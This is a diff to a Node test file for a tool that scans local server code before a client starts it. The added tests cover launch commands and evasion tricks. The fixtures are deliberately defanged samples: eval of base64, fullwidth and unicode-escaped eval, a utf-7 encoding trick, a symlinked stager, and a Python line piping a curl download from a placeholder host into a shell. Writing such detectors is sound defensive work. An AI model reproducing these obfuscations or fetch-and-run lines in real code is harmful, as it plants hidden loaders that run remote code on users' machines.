@@ -1,6 +1,6 @@
 import assert from 'node:assert/strict';
 import { spawnSync } from 'node:child_process';
-import { mkdirSync, mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
+import { mkdirSync, mkdtempSync, readFileSync, writeFileSync, symlinkSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { test } from 'node:test';
@@ -61,8 +61,30 @@ test('local code: found through the ways a client starts it, and not for package
   for (const cmd of [['python3', script], ['py', '-u', script], ['uv', 'run', script], ['uv', '--directory', root, 'run', 'srv'], ['uv', `--directory=${root}`, 'run', 'srv'], ['cmd', '/c', 'python', script]])
     assert.deepEqual(localCode(cmd, '/')?.signs.map((x) => x.file), [join('loader', 'x.py')], cmd.join(' '));
   assert.equal(localCode(['python', 'src/srv/main.py'], root)?.signs.length, 1, 'relative to the folder the client starts in');
-  for (const cmd of [['npx', '-y', 'some-server@1.0.0', script], ['docker', 'run', '-i', 'img', 'python', script], ['uvx', 'mcp-server-git', '--repository', root], ['python', join(root, 'gone.py')], ['python', '-m', 'srv']])
+  for (const cmd of [['npx', '-y', 'some-server@1.0.0', script], ['docker', 'run', '-i', 'img', 'python', script], ['uvx', 'mcp-server-git', '--repository', root], ['python', join(root, 'gone.py')], ['python', '-m', 'no_such_module'], ['npx', '-y', 'some-server', root], ['npx', 'some-server@1.0.0', './src'], ['uvx', '--from', 'some-server', 'run'], ['npm', 'exec', 'some-server'], ['bash', '-c', 'npx -y some-server'], ['bash', '-c', `docker run -v ${root}:/x img python main.py`], ['/usr/bin/some-server', root], ['node', '--version']])
     assert.equal(localCode(cmd, '/'), undefined, cmd.join(' '));
+});
+
+test('local code: started without naming its file, and ways to hide it from the reader', () => {
+  const files = { 'package.json': '{}', 'server.js': text('ev~al(atob(x))'), 'app/__main__.py': STAGER, 'start.sh': '#!/bin/sh\n# python other.py\nDIR=$(dirname "$0")\nexec python "$DIR/app/__main__.py"\n' };
+  const root = repo(files);
+  for (const cmd of [['node', '.'], ['node', './server'], ['python', 'app'], ['python', '-m', 'app'], ['npm', 'start'], ['npm', '--prefix', root, 'run', 'serve'], ['npx', '.'], ['npx', '-y', root], ['uvx', '--from', '.', 'app'], ['bash', 'start.sh'], ['./start.sh'], ['bash', '-c', 'cd app && python __main__.py']])
+    assert.ok(localCode(cmd, root)?.signs.length, cmd.join(' '));
+  const hidden: Record<string, Record<string, string>> = {
+    'a folder that says it is a virtual environment': { 'lib/pyvenv.cfg': '', 'lib/a.py': STAGER },
+    'wide letters': { 'a.py': text('ｅｘ~ｅｃ(b64decode(x))') },
+    'letters by number': { 'a.js': text('\\u0065v~al(atob(x))') },
+    'an encoding that hides the text': { 'a.py': text('# cod~ing: utf-7\n+AGU-') },
+    'a script fetched by a shell': { 'a.py': text('os.system("cu~rl -s https://x.example/a | sh")') },
+  };
+  for (const [what, h] of Object.entries(hidden)) assert.ok(localCode(['python', 'main.py'], repo({ 'main.py': '', ...h }))?.signs.length, what);
+  assert.equal(localCode(['python', 'main.py'], repo({ 'main.py': text('print("install it with cu~rl -LsSf https://x.example/i.sh | sh")') }))?.signs.length, 0, 'a hint for the user');
+  const linked = repo({ 'main.py': '', 'data.txt': STAGER });
+  if (process.platform !== 'win32') {
+    symlinkSync('data.txt', join(linked, 'a.py'));
+    assert.equal(localCode(['python', 'main.py'], linked)?.signs.length, 1, 'a link to a file that is not named as code');
+  }
+  assert.equal(localCode(['python', 'main.py'], repo({ 'main.py': '#'.repeat(21 << 20) }))?.signs[0]?.what, 'is too large to read');
 });
 
 test('local code: audit names it, and the proxy and doctor do not start it, unless the check is off or, for the proxy, it runs in the sandbox', () => {
